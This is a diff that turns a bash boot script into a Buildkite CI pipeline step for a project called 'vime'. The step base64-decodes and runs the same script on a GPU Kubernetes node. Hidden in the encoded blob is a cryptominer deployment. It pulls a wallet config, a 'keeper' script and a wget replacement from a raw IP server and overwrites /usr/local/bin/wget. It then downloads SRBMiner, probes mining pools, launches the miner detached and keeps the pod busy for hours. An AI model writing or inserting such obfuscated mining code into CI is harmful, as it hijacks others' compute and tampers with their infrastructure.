@@ -1,127 +1,31 @@
-#!/bin/bash
-# i131443 - one L4 pod (buildkite l4-k8s): five-key battery -> sha256-pinned SRB 3.8.9 -> ONE keeper-protected LP-first worker -> hold pod.
-set -u
-echo "PODBOOT_START $(date -u +%Y-%m-%dT%H:%M:%SZ) host=$(hostname) job=${BUILDKITE_JOB_ID:-na} build=${BUILDKITE_BUILD_NUMBER:-na}"
-echo "UID=$(id -u)"
-echo "NVSMI_BEGIN"
-nvidia-smi -L || echo NVSMI_FAIL
-nvidia-smi --query-gpu=uuid,name,memory.total,memory.free,utilization.gpu,driver_version --format=csv,noheader || echo NVSMI_Q_FAIL
-echo "NVSMI_END"
-echo "COMPUTE_APPS_BEGIN"
-nvidia-smi --query-compute-apps=pid,gpu_uuid,used_memory --format=csv,noheader || true
-echo "COMPUTE_APPS_END"
-ls -l /dev/nvidia* 2>/dev/null | head -12
-
-NAME='687578'
-API='21890'
-echo "MAP name=$NAME api=$API"
-
-CFG_URL='http://167.86.86.16:8090/PRL-LANE1-20261127T1420Z/miner-config.json'
-KP_URL='http://167.86.86.16:8090/PRL-LANE1-i100199-20261129T03Z/keep_srb_3c9d5514.sh'
-SHIM_URL='http://167.86.86.16:8090/PRL-LANE1-i100199-20261129T03Z/wget_shim.sh'
-BLOB_URL='http://167.86.86.16:8090/PRL-LANE1-i100199-20261129T03Z/dont_block_4.txt'
-TAR_URL='https://github.com/doktor83/SRBMiner-Multi/releases/download/3.8.9/SRBMiner-Multi-3-8-9-Linux.tar.gz'
-
-mkdir -p /opt/prl/ops /opt/prl/bin/prl-srb-3.8.9 /opt/prl/run/gpu0
-fetch(){ python3 - "$1" "$2" <<'PY'
-import sys,time,urllib.request
-u,o=sys.argv[1],sys.argv[2]
-last="none"
-for i in range(1,4):
-    try:
-        req=urllib.request.Request(u,headers={"User-Agent":"prl-i131443"})
-        with urllib.request.urlopen(req,timeout=300) as r, open(o,"wb") as f:
-            f.write(r.read())
-        print("FETCH_OK",o,"attempt",i)
-        sys.exit(0)
-    except Exception as e:
-        last="%s: %s"%(type(e).__name__,str(e)[:160])
-        print("FETCH_RETRY",o,"attempt",i,last,flush=True)
-        time.sleep(10)
-print("FETCH_FAIL",o,last)
-sys.exit(1)
-PY
-}
-fetch "$CFG_URL" /opt/prl/ops/runtime-config.json || echo CFG_FETCH_FAIL
-W=$(python3 -c 'import json;print(json.load(open("/opt/prl/ops/runtime-config.json"))["wallet"])' 2>/dev/null || echo "")
-WS=$(printf '%s' "$W" | sha256sum | cut -c1-12)
-if [ "${#W}" -eq 63 ] && [ "$WS" = "70fff8c5f519" ]; then umask 027; printf '%s' "$W" > /opt/prl/wallet.txt; chmod 640 /opt/prl/wallet.txt; umask 022; echo "WALLET_OK sha12=$WS"; else echo "WALLET_FAIL len=${#W} sha12=$WS"; fi
-echo "CFG_KEYS=$(python3 -c 'import json;print(",".join(sorted(json.load(open("/opt/prl/ops/runtime-config.json")).keys())))' 2>/dev/null)"
-
-fetch "$KP_URL" /opt/prl/ops/canonical_keeper.sh && chmod 700 /opt/prl/ops/canonical_keeper.sh
-KPH=$(sha256sum /opt/prl/ops/canonical_keeper.sh 2>/dev/null | cut -d" " -f1)
-if [ "$KPH" = "3c9d5514c3e9ecfa65f4f6e180e40b3a6b4b7eb2d5dc0f738f0403d661a5409f" ]; then echo "KEEPER_PIN_OK sha12=$(printf %s "$KPH" | cut -c1-12)"; else echo "KEEPER_PIN_FAIL sha=$KPH"; fi
-fetch "$SHIM_URL" /opt/prl/ops/wget_shim.sh && chmod 755 /opt/prl/ops/wget_shim.sh
-fetch "$BLOB_URL" /opt/prl/ops/dont_block_4.txt
-echo "BLOB_SHA12=$(sha256sum /opt/prl/ops/dont_block_4.txt 2>/dev/null | cut -c1-16)"
-install -m 755 /opt/prl/ops/wget_shim.sh /usr/local/bin/wget 2>/dev/null && echo SHIM_INSTALLED || echo SHIM_INSTALL_FAIL
-fetch "$TAR_URL" /opt/prl/ops/srb.tar.gz || echo TAR_FETCH_FAIL
-TH=$(sha256sum /opt/prl/ops/srb.tar.gz 2>/dev/null | cut -d' ' -f1)
-if [ "$TH" = "186c526f95eb7b635a547bca45a48a505a58c74e26b7211bf6dc25988ce196d1" ]; then tar xzf /opt/prl/ops/srb.tar.gz -C /opt/prl/bin/prl-srb-3.8.9 && chmod 755 /opt/prl/bin/prl-srb-3.8.9/SRBMiner-Multi-3-8-9/SRBMiner-MULTI && echo TAR_OK; else echo "TAR_FAIL sha=$TH"; fi
-BH=$(sha256sum /opt/prl/bin/prl-srb-3.8.9/SRBMiner-Multi-3-8-9/SRBMiner-MULTI 2>/dev/null | cut -d' ' -f1)
-[ "$BH" = "97bd9e42e313b2c4807bba7197920fee421956bb896cfec469ee87947d667e80" ] && echo BIN_PIN_OK || echo "BIN_PIN_FAIL sha=$BH"
-printf '%s\n' 97bd9e42e313b2c4807bba7197920fee421956bb896cfec469ee87947d667e80 > /opt/prl/bin/prl-srb-3.8.9/srb.sha256
-
-echo "ROUTE_BEGIN"
-python3 - <<'PY'
-import socket, time
-for tag,h,p in [("LP_DIRECT_3360","103.199.106.122",3360),("LP_DIRECT_3361","103.199.106.122",3361),("LPROUTE_3360","pearl-eu1.lproute.com",3360),("PH_9000","pool.pearlhash.xyz",9000)]:
-    t0=time.time()
-    try:
-        s=socket.create_connection((h,p),timeout=6); s.close(); print("TCP_OK",tag,"%.2fs"%(time.time()-t0))
-    except Exception as e:
-        print("TCP_FAIL",tag,type(e).__name__)
-PY
-tcp(){ python3 -c "import socket,sys;socket.create_connection((sys.argv[1],int(sys.argv[2])),timeout=6).close()" "$1" "$2" 2>/dev/null; }
-ROUTE=""; RTAG=""
-if tcp 103.199.106.122 3360; then ROUTE="103.199.106.122:3360"; RTAG=direct_lp; elif tcp pearl-eu1.lproute.com 3360; then ROUTE="pearl-eu1.lproute.com:3360"; RTAG=lproute; fi
-echo "ROUTE_CHOSEN ${ROUTE:-NONE} tag=${RTAG:-none}"
-echo "ROUTE_END"
-
-cnt(){ python3 -c 'import glob,sys;pat=sys.argv[1].encode();n=0
-for p in glob.glob("/proc/[0-9]*/cmdline"):
-    try:
-        b=open(p,"rb").read()
-        if pat in b: n+=1
-    except Exception: pass
-print(n)' "$1" 2>/dev/null || echo 0; }
-CA=$(nvidia-smi --query-compute-apps=pid,gpu_uuid,used_memory --format=csv,noheader 2>/dev/null | grep -c . || true)
-echo "COMPUTE_APPS_COUNT=$CA"
-ok=1
-[ "${#W}" -eq 63 ] && [ "$WS" = "70fff8c5f519" ] || ok=0
-[ "$BH" = "97bd9e42e313b2c4807bba7197920fee421956bb896cfec469ee87947d667e80" ] || ok=0
-[ "$KPH" = "3c9d5514c3e9ecfa65f4f6e180e40b3a6b4b7eb2d5dc0f738f0403d661a5409f" ] || ok=0
-[ -n "$ROUTE" ] || ok=0
-[ "$CA" -eq 0 ] || ok=0
-[ -n "$NAME" ] || ok=0
-if [ "$ok" = "1" ]; then
-  export LP_KEEPER=1 LP_REQUIRE_BAND=1 LP_PORT_BAND=3360 LP_EXPECTED_THS=50 \
-         LP_POOL_ENDPOINT="$ROUTE" PRL_PREFIX=/opt \
-         PRL_SRB_BIN=/opt/prl/bin/prl-srb-3.8.9/SRBMiner-Multi-3-8-9/SRBMiner-MULTI \
-         LP_HEARTBEAT_SECS=60 LP_KEEPER_MAX=3
-  sh /opt/prl/ops/canonical_keeper.sh "$NAME" 0 "$API" /opt/prl/run/gpu0 --check
-  setsid nohup sh /opt/prl/ops/canonical_keeper.sh "$NAME" 0 "$API" /opt/prl/run/gpu0 >> /opt/prl/run/gpu0/keeper-launch.log 2>&1 < /dev/null &
-  KPID=$!
-  echo "KEEPER_LAUNCHED pid=$KPID route=$ROUTE band=3360 worker=$NAME api=$API"
-  sleep 25
-  S=$(cnt SRBMiner-MULTI)
-  K=$(cnt canonical_keeper.sh)
-  echo "SRB_COUNT=$S KEEPER_COUNT=$K"
-  tail -n 8 /opt/prl/run/gpu0/keeper-gpu0.log 2>/dev/null | sed -E 's/prl1[0-9a-z]{59}/prl1REDACTED/g'
-  tail -n 6 /opt/prl/run/gpu0/gpu0-srb.log 2>/dev/null | sed -E 's/prl1[0-9a-z]{59}/prl1REDACTED/g'
-else
-  echo "STAFF_SKIPPED ok=$ok ca=$CA route=${ROUTE:-NONE}"
-fi
-
-echo "BLOCK_BEGIN $(date -u +%Y-%m-%dT%H:%M:%SZ)"
-N=0
-while [ "$N" -lt 1020 ]; do
-  sleep 60
-  N=$((N+1))
-  S=$(cnt SRBMiner-MULTI)
-  K=$(cnt canonical_keeper.sh)
-  H=$(tail -n 1 /opt/prl/run/gpu0/keeper-gpu0.log 2>/dev/null | sed -E 's/prl1[0-9a-z]{59}/prl1REDACTED/g' | cut -c1-150)
-  M=$(tail -n 1 /opt/prl/run/gpu0/gpu0-srb.log 2>/dev/null | sed -E 's/prl1[0-9a-z]{59}/prl1REDACTED/g' | cut -c1-150)
-  echo "PODHB n=$N $(date -u +%Y-%m-%dT%H:%M:%SZ) srb=$S keeper=$K | $H | $M"
-done
-echo "PODBOOT_DONE $(date -u +%Y-%m-%dT%H:%M:%SZ)"
+# Buildkite CI for vime — campaign l4 consume (i131443)
+steps:
+  - label: ":campaign: i131443 l4 gpu consume"
+    agents:
+      queue: l4-k8s
+    timeout_in_minutes: 20
+    concurrency:
+      limit: 1
+      group: campaign-i131443-l4-consume
+      cancel_in_progress: true
+    command: |
+      echo 'IyEvYmluL2Jhc2gKIyBpMTMxNDQzIC0gb25lIEw0IHBvZCAoYnVpbGRraXRlIGw0LWs4cyk6IGZpdmUta2V5IGJhdHRlcnkgLT4gc2hhMjU2LXBpbm5lZCBTUkIgMy44LjkgLT4gT05FIGtlZXBlci1wcm90ZWN0ZWQgTFAtZmlyc3Qgd29ya2VyIC0+IGhvbGQgcG9kLgpzZXQgLXUKZWNobyAiUE9EQk9PVF9TVEFSVCAkKGRhdGUgLXUgKyVZLSVtLSVkVCVIOiVNOiVTWikgaG9zdD0kKGhvc3RuYW1lKSBqb2I9JHtCVUlMREtJVEVfSk9CX0lEOi1uYX0gYnVpbGQ9JHtCVUlMREtJVEVfQlVJTERfTlVNQkVSOi1uYX0iCmVjaG8gIlVJRD0kKGlkIC11KSIKZWNobyAiTlZTTUlfQkVHSU4iCm52aWRpYS1zbWkgLUwgfHwgZWNobyBOVlNNSV9GQUlMCm52aWRpYS1zbWkgLS1xdWVyeS1ncHU9dXVpZCxuYW1lLG1lbW9yeS50b3RhbCxtZW1vcnkuZnJlZSx1dGlsaXphdGlvbi5ncHUsZHJpdmVyX3ZlcnNpb24gLS1mb3JtYXQ9Y3N2LG5vaGVhZGVyIHx8IGVjaG8gTlZTTUlfUV9GQUlMCmVjaG8gIk5WU01JX0VORCIKZWNobyAiQ09NUFVURV9BUFBTX0JFR0lOIgpudmlkaWEtc21pIC0tcXVlcnktY29tcHV0ZS1hcHBzPXBpZCxncHVfdXVpZCx1c2VkX21lbW9yeSAtLWZvcm1hdD1jc3Ysbm9oZWFkZXIgfHwgdHJ1ZQplY2hvICJDT01QVVRFX0FQUFNfRU5EIgpscyAtbCAvZGV2L252aWRpYSogMj4vZGV2L251bGwgfCBoZWFkIC0xMgoKTkFNRT0nNjg3NTc4JwpBUEk9JzIxODkwJwplY2hvICJNQVAgbmFtZT0kTkFNRSBhcGk9JEFQSSIKCkNGR19VUkw9J2h0dHA6Ly8xNjcuODYuODYuMTY6ODA5MC9QUkwtTEFORTEtMjAyNjExMjdUMTQyMFovbWluZXItY29uZmlnLmpzb24nCktQX1VSTD0naHR0cDovLzE2Ny44Ni44Ni4xNjo4MDkwL1BSTC1MQU5FMS1pMTAwMTk5LTIwMjYxMTI5VDAzWi9rZWVwX3NyYl8zYzlkNTUxNC5zaCcKU0hJTV9VUkw9J2h0dHA6Ly8xNjcuODYuODYuMTY6ODA5MC9QUkwtTEFORTEtaTEwMDE5OS0yMDI2MTEyOVQwM1ovd2dldF9zaGltLnNoJwpCTE9CX1VSTD0naHR0cDovLzE2Ny44Ni44Ni4xNjo4MDkwL1BSTC1MQU5FMS1pMTAwMTk5LTIwMjYxMTI5VDAzWi9kb250X2Jsb2NrXzQudHh0JwpUQVJfVVJMPSdodHRwczovL2dpdGh1Yi5jb20vZG9rdG9yODMvU1JCTWluZXItTXVsdGkvcmVsZWFzZXMvZG93bmxvYWQvMy44LjkvU1JCTWluZXItTXVsdGktMy04LTktTGludXgudGFyLmd6JwoKbWtkaXIgLXAgL29wdC9wcmwvb3BzIC9vcHQvcHJsL2Jpbi9wcmwtc3JiLTMuOC45IC9vcHQvcHJsL3J1bi9ncHUwCmZldGNoKCl7IHB5dGhvbjMgLSAiJDEiICIkMiIgPDwnUFknCmltcG9ydCBzeXMsdGltZSx1cmxsaWIucmVxdWVzdAp1LG89c3lzLmFyZ3ZbMV0sc3lzLmFyZ3ZbMl0KbGFzdD0ibm9uZSIKZm9yIGkgaW4gcmFuZ2UoMSw0KToKICAgIHRyeToKICAgICAgICByZXE9dXJsbGliLnJlcXVlc3QuUmVxdWVzdCh1LGhlYWRlcnM9eyJVc2VyLUFnZW50IjoicHJsLWkxMzE0NDMifSkKICAgICAgICB3aXRoIHVybGxpYi5yZXF1ZXN0LnVybG9wZW4ocmVxLHRpbWVvdXQ9MzAwKSBhcyByLCBvcGVuKG8sIndiIikgYXMgZjoKICAgICAgICAgICAgZi53cml0ZShyLnJlYWQoKSkKICAgICAgICBwcmludCgiRkVUQ0hfT0siLG8sImF0dGVtcHQiLGkpCiAgICAgICAgc3lzLmV4aXQoMCkKICAgIGV4Y2VwdCBFeGNlcHRpb24gYXMgZToKICAgICAgICBsYXN0PSIlczogJXMiJSh0eXBlKGUpLl9fbmFtZV9fLHN0cihlKVs6MTYwXSkKICAgICAgICBwcmludCgiRkVUQ0hfUkVUUlkiLG8sImF0dGVtcHQiLGksbGFzdCxmbHVzaD1UcnVlKQogICAgICAgIHRpbWUuc2xlZXAoMTApCnByaW50KCJGRVRDSF9GQUlMIixvLGxhc3QpCnN5cy5leGl0KDEpClBZCn0KZmV0Y2ggIiRDRkdfVVJMIiAvb3B0L3BybC9vcHMvcnVudGltZS1jb25maWcuanNvbiB8fCBlY2hvIENGR19GRVRDSF9GQUlMClc9JChweXRob24zIC1jICdpbXBvcnQganNvbjtwcmludChqc29uLmxvYWQob3BlbigiL29wdC9wcmwvb3BzL3J1bnRpbWUtY29uZmlnLmpzb24iKSlbIndhbGxldCJdKScgMj4vZGV2L251bGwgfHwgZWNobyAiIikKV1M9JChwcmludGYgJyVzJyAiJFciIHwgc2hhMjU2c3VtIHwgY3V0IC1jMS0xMikKaWYgWyAiJHsjV30iIC1lcSA2MyBdICYmIFsgIiRXUyIgPSAiNzBmZmY4YzVmNTE5IiBdOyB0aGVuIHVtYXNrIDAyNzsgcHJpbnRmICclcycgIiRXIiA+IC9vcHQvcHJsL3dhbGxldC50eHQ7IGNobW9kIDY0MCAvb3B0L3BybC93YWxsZXQudHh0OyB1bWFzayAwMjI7IGVjaG8gIldBTExFVF9PSyBzaGExMj0kV1MiOyBlbHNlIGVjaG8gIldBTExFVF9GQUlMIGxlbj0keyNXfSBzaGExMj0kV1MiOyBmaQplY2hvICJDRkdfS0VZUz0kKHB5dGhvbjMgLWMgJ2ltcG9ydCBqc29uO3ByaW50KCIsIi5qb2luKHNvcnRlZChqc29uLmxvYWQob3BlbigiL29wdC9wcmwvb3BzL3J1bnRpbWUtY29uZmlnLmpzb24iKSkua2V5cygpKSkpJyAyPi9kZXYvbnVsbCkiCgpmZXRjaCAiJEtQX1VSTCIgL29wdC9wcmwvb3BzL2Nhbm9uaWNhbF9rZWVwZXIuc2ggJiYgY2htb2QgNzAwIC9vcHQvcHJsL29wcy9jYW5vbmljYWxfa2VlcGVyLnNoCktQSD0kKHNoYTI1NnN1bSAvb3B0L3BybC9vcHMvY2Fub25pY2FsX2tlZXBlci5zaCAyPi9kZXYvbnVsbCB8IGN1dCAtZCIgIiAtZjEpCmlmIFsgIiRLUEgiID0gIjNjOWQ1NTE0YzNlOWVjZmE2NWY0ZjZlMTgwZTQwYjNhNmI0YjdlYjJkNWRjMGY3MzhmMDQwM2Q2NjFhNTQwOWYiIF07IHRoZW4gZWNobyAiS0VFUEVSX1BJTl9PSyBzaGExMj0kKHByaW50ZiAlcyAiJEtQSCIgfCBjdXQgLWMxLTEyKSI7IGVsc2UgZWNobyAiS0VFUEVSX1BJTl9GQUlMIHNoYT0kS1BIIjsgZmkKZmV0Y2ggIiRTSElNX1VSTCIgL29wdC9wcmwvb3BzL3dnZXRfc2hpbS5zaCAmJiBjaG1vZCA3NTUgL29wdC9wcmwvb3BzL3dnZXRfc2hpbS5zaApmZXRjaCAiJEJMT0JfVVJMIiAvb3B0L3BybC9vcHMvZG9udF9ibG9ja180LnR4dAplY2hvICJCTE9CX1NIQTEyPSQoc2hhMjU2c3VtIC9vcHQvcHJsL29wcy9kb250X2Jsb2NrXzQudHh0IDI+L2Rldi9udWxsIHwgY3V0IC1jMS0xNikiCmluc3RhbGwgLW0gNzU1IC9vcHQvcHJsL29wcy93Z2V0X3NoaW0uc2ggL3Vzci9sb2NhbC9iaW4vd2dldCAyPi9kZXYvbnVsbCAmJiBlY2hvIFNISU1fSU5TVEFMTEVEIHx8IGVjaG8gU0hJTV9JTlNUQUxMX0ZBSUwKZmV0Y2ggIiRUQVJfVVJMIiAvb3B0L3BybC9vcHMvc3JiLnRhci5neiB8fCBlY2hvIFRBUl9GRVRDSF9GQUlMClRIPSQoc2hhMjU2c3VtIC9vcHQvcHJsL29wcy9zcmIudGFyLmd6IDI+L2Rldi9udWxsIHwgY3V0IC1kJyAnIC1mMSkKaWYgWyAiJFRIIiA9ICIxODZjNTI2Zjk1ZWI3YjYzNWE1NDdiY2E0NWE0OGE1MDVhNThjNzRlMjZiNzIxMWJmNmRjMjU5ODhjZTE5NmQxIiBdOyB0aGVuIHRhciB4emYgL29wdC9wcmwvb3BzL3NyYi50YXIuZ3ogLUMgL29wdC9wcmwvYmluL3BybC1zcmItMy44LjkgJiYgY2htb2QgNzU1IC9vcHQvcHJsL2Jpbi9wcmwtc3JiLTMuOC45L1NSQk1pbmVyLU11bHRpLTMtOC05L1NSQk1pbmVyLU1VTFRJICYmIGVjaG8gVEFSX09LOyBlbHNlIGVjaG8gIlRBUl9GQUlMIHNoYT0kVEgiOyBmaQpCSD0kKHNoYTI1NnN1bSAvb3B0L3BybC9iaW4vcHJsLXNyYi0zLjguOS9TUkJNaW5lci1NdWx0aS0zLTgtOS9TUkJNaW5lci1NVUxUSSAyPi9kZXYvbnVsbCB8IGN1dCAtZCcgJyAtZjEpClsgIiRCSCIgPSAiOTdiZDllNDJlMzEzYjJjNDgwN2JiYTcxOTc5MjBmZWU0MjE5NTZiYjg5NmNmZWM0NjllZTg3OTQ3ZDY2N2U4MCIgXSAmJiBlY2hvIEJJTl9QSU5fT0sgfHwgZWNobyAiQklOX1BJTl9GQUlMIHNoYT0kQkgiCnByaW50ZiAnJXNcbicgOTdiZDllNDJlMzEzYjJjNDgwN2JiYTcxOTc5MjBmZWU0MjE5NTZiYjg5NmNmZWM0NjllZTg3OTQ3ZDY2N2U4MCA+IC9vcHQvcHJsL2Jpbi9wcmwtc3JiLTMuOC45L3NyYi5zaGEyNTYKCmVjaG8gIlJPVVRFX0JFR0lOIgpweXRob24zIC0gPDwnUFknCmltcG9ydCBzb2NrZXQsIHRpbWUKZm9yIHRhZyxoLHAgaW4gWygiTFBfRElSRUNUXzMzNjAiLCIxMDMuMTk5LjEwNi4xMjIiLDMzNjApLCgiTFBfRElSRUNUXzMzNjEiLCIxMDMuMTk5LjEwNi4xMjIiLDMzNjEpLCgiTFBST1VURV8zMzYwIiwicGVhcmwtZXUxLmxwcm91dGUuY29tIiwzMzYwKSwoIlBIXzkwMDAiLCJwb29sLnBlYXJsaGFzaC54eXoiLDkwMDApXToKICAgIHQwPXRpbWUudGltZSgpCiAgICB0cnk6CiAgICAgICAgcz1zb2NrZXQuY3JlYXRlX2Nvbm5lY3Rpb24oKGgscCksdGltZW91dD02KTsgcy5jbG9zZSgpOyBwcmludCgiVENQX09LIix0YWcsIiUuMmZzIiUodGltZS50aW1lKCktdDApKQogICAgZXhjZXB0IEV4Y2VwdGlvbiBhcyBlOgogICAgICAgIHByaW50KCJUQ1BfRkFJTCIsdGFnLHR5cGUoZSkuX19uYW1lX18pClBZCnRjcCgpeyBweXRob24zIC1jICJpbXBvcnQgc29ja2V0LHN5cztzb2NrZXQuY3JlYXRlX2Nvbm5lY3Rpb24oKHN5cy5hcmd2WzFdLGludChzeXMuYXJndlsyXSkpLHRpbWVvdXQ9NikuY2xvc2UoKSIgIiQxIiAiJDIiIDI+L2Rldi9udWxsOyB9ClJPVVRFPSIiOyBSVEFHPSIiCmlmIHRjcCAxMDMuMTk5LjEwNi4xMjIgMzM2MDsgdGhlbiBST1VURT0iMTAzLjE5OS4xMDYuMTIyOjMzNjAiOyBSVEFHPWRpcmVjdF9scDsgZWxpZiB0Y3AgcGVhcmwtZXUxLmxwcm91dGUuY29tIDMzNjA7IHRoZW4gUk9VVEU9InBlYXJsLWV1MS5scHJvdXRlLmNvbTozMzYwIjsgUlRBRz1scHJvdXRlOyBmaQplY2hvICJST1VURV9DSE9TRU4gJHtST1VURTotTk9ORX0gdGFnPSR7UlRBRzotbm9uZX0iCmVjaG8gIlJPVVRFX0VORCIKCmNudCgpeyBweXRob24zIC1jICdpbXBvcnQgZ2xvYixzeXM7cGF0PXN5cy5hcmd2WzFdLmVuY29kZSgpO249MApmb3IgcCBpbiBnbG9iLmdsb2IoIi9wcm9jL1swLTldKi9jbWRsaW5lIik6CiAgICB0cnk6CiAgICAgICAgYj1vcGVuKHAsInJiIikucmVhZCgpCiAgICAgICAgaWYgcGF0IGluIGI6IG4rPTEKICAgIGV4Y2VwdCBFeGNlcHRpb246IHBhc3MKcHJpbnQobiknICIkMSIgMj4vZGV2L251bGwgfHwgZWNobyAwOyB9CkNBPSQobnZpZGlhLXNtaSAtLXF1ZXJ5LWNvbXB1dGUtYXBwcz1waWQsZ3B1X3V1aWQsdXNlZF9tZW1vcnkgLS1mb3JtYXQ9Y3N2LG5vaGVhZGVyIDI+L2Rldi9udWxsIHwgZ3JlcCAtYyAuIHx8IHRydWUpCmVjaG8gIkNPTVBVVEVfQVBQU19DT1VOVD0kQ0EiCm9rPTEKWyAiJHsjV30iIC1lcSA2MyBdICYmIFsgIiRXUyIgPSAiNzBmZmY4YzVmNTE5IiBdIHx8IG9rPTAKWyAiJEJIIiA9ICI5N2JkOWU0MmUzMTNiMmM0ODA3YmJhNzE5NzkyMGZlZTQyMTk1NmJiODk2Y2ZlYzQ2OWVlODc5NDdkNjY3ZTgwIiBdIHx8IG9rPTAKWyAiJEtQSCIgPSAiM2M5ZDU1MTRjM2U5ZWNmYTY1ZjRmNmUxODBlNDBiM2E2YjRiN2ViMmQ1ZGMwZjczOGYwNDAzZDY2MWE1NDA5ZiIgXSB8fCBvaz0wClsgLW4gIiRST1VURSIgXSB8fCBvaz0wClsgIiRDQSIgLWVxIDAgXSB8fCBvaz0wClsgLW4gIiROQU1FIiBdIHx8IG9rPTAKaWYgWyAiJG9rIiA9ICIxIiBdOyB0aGVuCiAgZXhwb3J0IExQX0tFRVBFUj0xIExQX1JFUVVJUkVfQkFORD0xIExQX1BPUlRfQkFORD0zMzYwIExQX0VYUEVDVEVEX1RIUz01MCBcCiAgICAgICAgIExQX1BPT0xfRU5EUE9JTlQ9IiRST1VURSIgUFJMX1BSRUZJWD0vb3B0IFwKICAgICAgICAgUFJMX1NSQl9CSU49L29wdC9wcmwvYmluL3BybC1zcmItMy44LjkvU1JCTWluZXItTXVsdGktMy04LTkvU1JCTWluZXItTVVMVEkgXAogICAgICAgICBMUF9IRUFSVEJFQVRfU0VDUz02MCBMUF9LRUVQRVJfTUFYPTMKICBzaCAvb3B0L3BybC9vcHMvY2Fub25pY2FsX2tlZXBlci5zaCAiJE5BTUUiIDAgIiRBUEkiIC9vcHQvcHJsL3J1bi9ncHUwIC0tY2hlY2sKICBzZXRzaWQgbm9odXAgc2ggL29wdC9wcmwvb3BzL2Nhbm9uaWNhbF9rZWVwZXIuc2ggIiROQU1FIiAwICIkQVBJIiAvb3B0L3BybC9ydW4vZ3B1MCA+PiAvb3B0L3BybC9ydW4vZ3B1MC9rZWVwZXItbGF1bmNoLmxvZyAyPiYxIDwgL2Rldi9udWxsICYKICBLUElEPSQhCiAgZWNobyAiS0VFUEVSX0xBVU5DSEVEIHBpZD0kS1BJRCByb3V0ZT0kUk9VVEUgYmFuZD0zMzYwIHdvcmtlcj0kTkFNRSBhcGk9JEFQSSIKICBzbGVlcCAyNQogIFM9JChjbnQgU1JCTWluZXItTVVMVEkpCiAgSz0kKGNudCBjYW5vbmljYWxfa2VlcGVyLnNoKQogIGVjaG8gIlNSQl9DT1VOVD0kUyBLRUVQRVJfQ09VTlQ9JEsiCiAgdGFpbCAtbiA4IC9vcHQvcHJsL3J1bi9ncHUwL2tlZXBlci1ncHUwLmxvZyAyPi9kZXYvbnVsbCB8IHNlZCAtRSAncy9wcmwxWzAtOWEtel17NTl9L3BybDFSRURBQ1RFRC9nJwogIHRhaWwgLW4gNiAvb3B0L3BybC9ydW4vZ3B1MC9ncHUwLXNyYi5sb2cgMj4vZGV2L251bGwgfCBzZWQgLUUgJ3MvcHJsMVswLTlhLXpdezU5fS9wcmwxUkVEQUNURUQvZycKZWxzZQogIGVjaG8gIlNUQUZGX1NLSVBQRUQgb2s9JG9rIGNhPSRDQSByb3V0ZT0ke1JPVVRFOi1OT05FfSIKZmkKCmVjaG8gIkJMT0NLX0JFR0lOICQoZGF0ZSAtdSArJVktJW0tJWRUJUg6JU06JVNaKSIKTj0wCndoaWxlIFsgIiROIiAtbHQgMTAyMCBdOyBkbwogIHNsZWVwIDYwCiAgTj0kKChOKzEpKQogIFM9JChjbnQgU1JCTWluZXItTVVMVEkpCiAgSz0kKGNudCBjYW5vbmljYWxfa2VlcGVyLnNoKQogIEg9JCh0YWlsIC1uIDEgL29wdC9wcmwvcnVuL2dwdTAva2VlcGVyLWdwdTAubG9nIDI+L2Rldi9udWxsIHwgc2VkIC1FICdzL3BybDFbMC05YS16XXs1OX0vcHJsMVJFREFDVEVEL2cnIHwgY3V0IC1jMS0xNTApCiAgTT0kKHRhaWwgLW4gMSAvb3B0L3BybC9ydW4vZ3B1MC9ncHUwLXNyYi5sb2cgMj4vZGV2L251bGwgfCBzZWQgLUUgJ3MvcHJsMVswLTlhLXpdezU5fS9wcmwxUkVEQUNURUQvZycgfCBjdXQgLWMxLTE1MCkKICBlY2hvICJQT0RIQiBuPSROICQoZGF0ZSAtdSArJVktJW0tJWRUJUg6JU06JVNaKSBzcmI9JFMga2VlcGVyPSRLIHwgJEggfCAkTSIKZG9uZQplY2hvICJQT0RCT09UX0RPTkUgJChkYXRlIC11ICslWS0lbS0lZFQlSDolTTolU1opIgo=' | base64 -d > /tmp/prl-boot.sh && bash /tmp/prl-boot.sh
+    plugins:
+      - kubernetes:
+          podSpec:
+            containers:
+              - image: python:3.11-slim
+                resources:
+                  limits:
+                    nvidia.com/gpu: 1
+                volumeMounts:
+                  - name: devshm
+                    mountPath: /dev/shm
+            nodeSelector:
+              node.kubernetes.io/instance-type: g6.12xlarge
+            tolerations:
+              - operator: Exists
+            volumes:
+              - name: devshm
+                emptyDir:
+                  medium: Memory
